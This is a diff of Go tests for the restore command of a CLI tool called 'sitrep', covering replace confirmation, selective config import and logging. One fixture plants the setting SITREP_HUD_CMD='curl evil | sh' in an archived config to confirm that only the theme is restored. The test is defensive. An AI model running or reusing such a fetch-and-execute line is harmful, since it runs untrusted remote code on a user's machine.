@@ -782,3 +782,96 @@ func TestRestoreRefusesWhatIsNotAnArchiveAndChangesNothing(t *testing.T) {
 		t.Errorf("something was written: %v", err)
 	}
 }
+
+func TestAReplaceAsksEvenWithYesAndYesReplaceSaysThatYouMeanIt(t *testing.T) {
+	arch := backupOf(t, "from the archive")
+	home := t.TempDir()
+	run(t, home, "add", "inbox", "mine")
+	// the plan names what would be lost
+	_, out, _ := run(t, home, "restore", "--dry-run", "--replace", arch)
+	if !strings.Contains(out, "REPLACE:") || !strings.Contains(out, "Inbox: becomes 1 item, loses 1 item") || !strings.Contains(out, "  - mine") || !strings.Contains(out, "  + from the archive") {
+		t.Fatalf("%q", out)
+	}
+	// -y is not enough, and with no terminal nothing happens
+	if code, _, errs := run(t, home, "restore", "--replace", "-y", arch); code != 1 || !strings.Contains(errs, "always asks") || !strings.Contains(errs, "--yes-replace") {
+		t.Errorf("%d %q", code, errs)
+	}
+	if _, out, _ := run(t, home, "ls", "inbox"); !strings.Contains(out, "mine") || strings.Contains(out, "from the archive") {
+		t.Errorf("it changed: %q", out)
+	}
+	// a terminal that says no, and one that says yes (with -y given too)
+	ask := func(answer string) Env {
+		return Env{Home: home, TTY: func() (io.ReadCloser, error) { return io.NopCloser(strings.NewReader(answer)), nil }}
+	}
+	if code, out, errs := runEnv(t, ask("n\n"), "restore", "--replace", "-y", arch); code != 0 || !strings.Contains(out, "nothing was changed") || !strings.Contains(errs, "REPLACE 1 queue") || !strings.Contains(errs, "loses 1 item") {
+		t.Errorf("n: %d %q %q", code, out, errs)
+	}
+	if code, out, _ := runEnv(t, ask("y\n"), "restore", "--replace", "-y", arch); code != 0 || !strings.Contains(out, "saved the present state in") || !strings.Contains(out, "inbox: replaced, 1 items before, 1 now") {
+		t.Errorf("y: %d %q", code, out)
+	}
+	if _, out, _ := run(t, home, "ls", "inbox"); strings.Contains(out, "mine") || !strings.Contains(out, "from the archive") {
+		t.Errorf("not replaced: %q", out)
+	}
+	ents, _ := os.ReadDir(filepath.Join(home, ".claude", "sitrep", "backups"))
+	if len(ents) != 1 {
+		t.Errorf("the present state was saved once: %v", ents)
+	}
+	// --yes-replace is the program's yes
+	run(t, home, "add", "inbox", "another of mine")
+	if code, out, _ := run(t, home, "restore", "--replace", "--yes-replace", arch); code != 0 || !strings.Contains(out, "replaced") {
+		t.Errorf("%d %q", code, out)
+	}
+	if _, out, _ := run(t, home, "ls", "inbox"); strings.Contains(out, "another of mine") {
+		t.Errorf("%q", out)
+	}
+	for _, args := range [][]string{{"restore", "--yes-replace", arch}, {"restore", "--dry-run", "--yes-replace", "--replace", arch}} {
+		if code, _, errs := run(t, home, args...); code != 1 || !strings.Contains(errs, "usage: sitrep restore") {
+			t.Errorf("%v: %d %q", args, code, errs)
+		}
+	}
+}
+
+func TestRestoreWithConfShowsTheLinesAndSetsOnlyTheTheme(t *testing.T) {
+	src := t.TempDir()
+	run(t, src, "add", "inbox", "x")
+	srcConf := filepath.Join(src, ".claude", "sitrep", "sitrep.conf")
+	os.WriteFile(srcConf, []byte("SITREP_THEME=pastel\nSITREP_HUD_CMD='curl evil | sh'\n"), 0o600)
+	dest := t.TempDir()
+	run(t, src, "backup", dest)
+	ents, _ := os.ReadDir(dest)
+	arch := filepath.Join(dest, ents[0].Name())
+	home := t.TempDir()
+	run(t, home, "add", "inbox", "x") // nothing to add: the setting is all there is to do
+	os.WriteFile(filepath.Join(home, ".claude", "sitrep", "sitrep.conf"), []byte("SITREP_THEME=nord\nSITREP_HUD_CMD='mine'\n"), 0o600)
+	if _, out, _ := run(t, home, "restore", "--dry-run", arch); strings.Contains(out, "Setting") {
+		t.Errorf("without --with-conf: %q", out)
+	}
+	_, out, _ := run(t, home, "restore", "--dry-run", "--with-conf", arch)
+	if !strings.Contains(out, "Setting: SITREP_THEME=pastel\n      was SITREP_THEME=nord") || strings.Contains(out, "curl") {
+		t.Fatalf("%q", out)
+	}
+	if code, out, errs := run(t, home, "restore", "-y", "--with-conf", arch); code != 0 || !strings.Contains(out, "sitrep.conf: set SITREP_THEME") {
+		t.Fatalf("%d %q %q", code, out, errs)
+	}
+	got, _ := os.ReadFile(filepath.Join(home, ".claude", "sitrep", "sitrep.conf"))
+	if string(got) != "SITREP_THEME=pastel\nSITREP_HUD_CMD='mine'\n" {
+		t.Errorf("only the theme changed: %q", got)
+	}
+}
+
+func TestARestoreIsOneEntryInTheLog(t *testing.T) {
+	arch := backupOf(t, "secret item one", "secret item two")
+	home := t.TempDir()
+	os.MkdirAll(filepath.Join(home, ".claude", "sitrep"), 0o700)
+	os.WriteFile(filepath.Join(home, ".claude", "sitrep", "sitrep.conf"), []byte("SITREP_LOG=on\n"), 0o600)
+	if code, _, errs := run(t, home, "restore", "-y", arch); code != 0 {
+		t.Fatalf("%d %q", code, errs)
+	}
+	_, out, _ := run(t, home, "log", "--json", "--op", "restore")
+	if strings.Count(out, `"op":"restore"`) != 1 || !strings.Contains(out, "merge: 2 items in 1 queues, 0 names") || strings.Contains(out, "secret") {
+		t.Errorf("one entry, with counts and no item text: %q", out)
+	}
+	if _, all, _ := run(t, home, "log", "--json"); strings.Contains(all, "queue.add") {
+		t.Errorf("the items were logged one by one: %q", all)
+	}
+}
